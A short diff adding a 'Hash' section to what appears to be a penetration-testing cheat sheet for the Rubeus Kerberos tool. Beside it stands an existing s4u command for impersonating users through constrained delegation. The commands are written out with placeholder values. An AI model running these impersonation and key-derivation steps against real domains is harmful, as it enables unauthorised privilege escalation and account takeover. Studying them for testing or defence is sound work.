@@ -87,3 +87,11 @@ Rubeus.exe s4u /impersonateuser:<user to be impersonated> /msdsspn:<SPN that /us
 Rubeus.exe s4u /impersonateuser:<user to be impersonated> /msdsspn:<SPN that /user can delegate to> /user:<user with delegation rights> /altservice:ldap /ticket:<TGT for /user>
 ```
 
+# Hash
+
+* Generates the rc4_hmac of the password. 
+* If the user and domain are specified it also gets other hash forms such as aes ones. 
+
+```
+Rubeus.exe hash /password:<password> /user:<computername>$ /domain:<domain>
+```
